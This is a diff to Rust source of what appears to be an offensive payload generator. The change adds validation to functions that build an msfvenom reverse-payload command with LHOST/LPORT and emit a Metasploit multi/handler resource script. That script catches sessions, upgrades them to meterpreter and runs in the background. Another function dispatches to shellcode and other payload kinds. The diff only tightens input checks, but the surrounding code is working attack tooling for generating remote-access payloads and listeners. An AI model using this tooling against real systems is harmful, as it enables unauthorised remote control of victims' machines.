@@ -22,8 +22,11 @@ pub fn msfvenom_command(payload: &str, lhost: &str, lport: u16, format: &str, ou
     if payload.trim().is_empty() || payload.contains(char::is_whitespace) {
         bail!("invalid msf payload name: {payload:?}");
     }
-    if format.trim().is_empty() {
-        bail!("format is empty");
+    if format.trim().is_empty() || format.contains(char::is_whitespace) {
+        bail!("invalid format: {format:?}");
+    }
+    if out.trim().is_empty() || out.contains(char::is_whitespace) {
+        bail!("invalid output path (no spaces): {out:?}");
     }
     Ok(format!(
         "msfvenom -p {payload} LHOST={lhost} LPORT={lport} -f {format} -o {out}"
@@ -31,13 +34,19 @@ pub fn msfvenom_command(payload: &str, lhost: &str, lport: u16, format: &str, ou
 }
 
 /// `multi/handler` resource script that catches the payload above.
-pub fn msf_handler(payload: &str, lhost: &str, lport: u16) -> String {
-    format!(
+pub fn msf_handler(payload: &str, lhost: &str, lport: u16) -> Result<String> {
+    if lhost.trim().is_empty() {
+        bail!("lhost is empty");
+    }
+    if payload.trim().is_empty() || payload.contains(char::is_whitespace) {
+        bail!("invalid msf payload name: {payload:?}");
+    }
+    Ok(format!(
         "use exploit/multi/handler\n\
 set PAYLOAD {payload}\nset LHOST {lhost}\nset LPORT {lport}\n\
 set ExitOnSession false\nset AutoRunScript post/multi/manage/shell_to_meterpreter\n\
 exploit -j -z\n"
-    )
+    ))
 }
 
 pub fn generate(kind: &str, lhost: &str, lport: u16) -> Result<String> {
@@ -104,7 +113,7 @@ class Program {{
         ),
         "shellcode" => return shellcode(lhost, lport),
         "msf" => msfvenom_command(DEFAULT_MSF_PAYLOAD, lhost, lport, "exe", "payload.exe")?,
-        "msf-handler" => msf_handler(DEFAULT_MSF_PAYLOAD, lhost, lport),
+        "msf-handler" => msf_handler(DEFAULT_MSF_PAYLOAD, lhost, lport)?,
         other => bail!("unknown payload kind: {other} (try: {})", KINDS.join(", ")),
     };
     Ok(out)
